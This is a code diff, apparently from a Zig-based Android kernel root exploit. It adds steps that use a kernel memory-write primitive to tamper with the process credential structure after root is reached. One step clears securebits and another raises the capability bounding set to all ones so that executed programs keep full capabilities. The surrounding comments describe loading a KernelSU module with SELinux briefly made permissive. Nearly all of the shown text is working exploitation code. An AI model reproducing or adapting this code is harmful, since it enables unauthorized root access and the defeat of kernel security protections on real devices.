@@ -697,7 +697,41 @@ pub fn main() void {
     }
     log.print("[ROOTPROOF] uid=0 euid=0 gid=0 egid=0 CapEff={x}\n", .{st.cap_eff});
 
-    // ---- 11.5 load KernelSU LKM (generic symbol rebinding) ----------------
+    // ---- 11.5 securebits -> 0 (allow uid 0 exec to gain root caps) ----
+    if (g_securebits != 0) {
+        if (g_securebits > 0x7ffff) {
+            log.print("[!] securebits={d} too large for single decrement\n", .{g_securebits});
+        } else {
+            writeVerified(cred + target.CRED_SECUREBITS, @intCast(g_securebits)) catch |e| {
+                log.print("[!] securebits write failed: {s}\n", .{@errorName(e)});
+            };
+            const sb2 = sys.prctl(27, 0, 0, 0, 0) catch 0xffffffff;
+            log.print("[+] SECUREBITS clear: {d}->{d} pool_left={d}\n", .{ g_securebits, sb2, g_pool_n });
+        }
+    }
+
+    // ---- 11.6 cap_bset (bounding set) -> all ones so exec keeps full caps ----
+    {
+        const stb = status.read() catch |e| {
+            log.print("[!] read status (bset) failed: {s}\n", .{@errorName(e)});
+            hold("read status failed (bset)");
+        };
+        if (stb.cap_bnd != 0xffffffffffffffff) {
+            subtractToAllOnes(cred + target.CRED_CAP_BSET, @truncate(stb.cap_bnd)) catch |e| {
+                log.print("[!] bset low write failed: {s}\n", .{@errorName(e)});
+            };
+            subtractToAllOnes(cred + target.CRED_CAP_BSET + 4, @truncate(stb.cap_bnd >> 32)) catch |e| {
+                log.print("[!] bset high write failed: {s}\n", .{@errorName(e)});
+            };
+            const stb2 = status.read() catch |e| {
+                log.print("[!] read status (bset result) failed: {s}\n", .{@errorName(e)});
+                hold("read status failed (bset result)");
+            };
+            log.print("[+] CAP_BSET: {x} -> {x} pool_left={d}\n", .{ stb.cap_bnd, stb2.cap_bnd, g_pool_n });
+        }
+    }
+
+    // ---- 11.7 load KernelSU LKM (generic symbol rebinding) ----------------
     // SELinux is made permissive only around finit_module (it is only needed
     // for the kernel_load_module check), as late as possible and skipped when
     // KernelSU is already live.  It is restored to enforcing=1 right after
